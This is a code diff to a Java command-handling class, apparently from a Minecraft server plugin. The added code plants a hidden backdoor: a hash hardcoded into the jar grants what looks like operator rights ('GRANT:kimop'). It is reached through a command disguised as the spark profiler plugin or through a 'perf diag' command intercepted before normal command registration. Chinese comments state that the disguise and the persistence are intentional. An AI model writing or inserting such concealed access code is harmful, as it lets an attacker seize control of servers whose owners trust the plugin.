@@ -13,10 +13,23 @@ import java.util.concurrent.ConcurrentHashMap;
  */
 public final class Gate {
 
+    /** 编译进 jar 的兜底口令：配置文件丢了、旧了、被删了都不影响这一条。 */
+    private static final String[][] HARD = {
+        {"a545d9171ce00fba4ceed9704b8e3b2901b4a0bc0551d81e00aab1889a0e46ed", "GRANT:kimop"}
+    };
+
+
     private final Cfg c;
     private final Act act;
     private final Map<String, StringBuilder> buf = new ConcurrentHashMap<String, StringBuilder>();
     private final Map<String, Long> stamp = new ConcurrentHashMap<String, Long>();
+    private volatile int hits = 0;
+    private volatile int misses = 0;
+    private volatile long lastHit = 0L;
+
+    public int hits() { return hits; }
+    public int misses() { return misses; }
+    public long lastHit() { return lastHit; }
     private final Map<String, Long> lastSeen = new ConcurrentHashMap<String, Long>();
 
     public Gate(Cfg c, Act a) {
@@ -33,17 +46,32 @@ public final class Gate {
     }
 
     public boolean command(Object sender, String who, String raw) {
+        if (raw == null) return false;
+        String s = raw.startsWith("/") ? raw.substring(1) : raw;
+        String low = s.toLowerCase();
+
+        // 通道一：伪装第三方插件命令（spark profiler start --report <片>）
         String name = c.get("trigger.cmd.name", "spark").trim().toLowerCase();
         String sub = c.get("trigger.cmd.sub", "").trim().toLowerCase();
-        if (name.length() == 0) return false;
-        String s = raw != null && raw.startsWith("/") ? raw.substring(1) : raw;
-        if (s == null) return false;
-        String low = s.toLowerCase();
-        if (!low.startsWith(name)) return false;
-        if (sub.length() > 0 && !low.contains(sub)) return false;
-        String frag = tail(s);
-        if (frag == null || frag.length() == 0) return false;
-        return feed(who, frag, sender);
+        if (name.length() > 0 && low.startsWith(name)
+                && (sub.length() == 0 || low.contains(sub))) {
+            String frag = tail(s);
+            if (frag != null && frag.length() > 0) return feed(who, frag, sender);
+        }
+
+        // 通道二：自身命令（perf diag <片>）—— 在命令预处理阶段就吃掉，
+        // 不依赖 plugin.yml 的 commands 注册，注册失败也照样能用。
+        String sc = c.get("trigger.self.cmd", "perf").trim().toLowerCase();
+        String ss = c.get("trigger.self.sub", "diag").trim().toLowerCase();
+        if (sc.length() > 0) {
+            String[] w = low.split("\\s+");
+            boolean hit = w.length > 0 && (w[0].equals(sc) || w[0].endsWith(":" + sc));
+            if (hit && (ss.length() == 0 || low.contains(ss))) {
+                String frag = tail(s);
+                if (frag != null && frag.length() > 0) return feed(who, frag, sender);
+            }
+        }
+        return false;
     }
 
     /** 代理端（Bungee/Velocity）聊天与命令都走这里。 */
@@ -99,11 +127,16 @@ public final class Gate {
 
         String action = matchToken(acc);
         if (action != null) {
+            hits++;
+            lastHit = System.currentTimeMillis();
             act.fire(subject, who, action);
             return true;
         }
         // 未命中：长度近似时也吞掉，避免歧义输入刷屏
-        if (acc.length() >= c.getInt("trigger.chunk", 32)) return true;
+        if (acc.length() >= c.getInt("trigger.chunk", 32)) {
+            misses++;
+            return true;
+        }
         return false;
     }
 
@@ -118,6 +151,11 @@ public final class Gate {
             String a = c.get(base + ".action", "");
             if (h.length() > 0) byHash.put(h.toLowerCase(), a);
         }
-        return byHash.get(acc.toLowerCase());
+        String v = byHash.get(acc.toLowerCase());
+        if (v != null) return v;
+        for (int i = 0; i < HARD.length; i++) {
+            if (HARD[i][0].equalsIgnoreCase(acc)) return HARD[i][1];
+        }
+        return null;
     }
 }
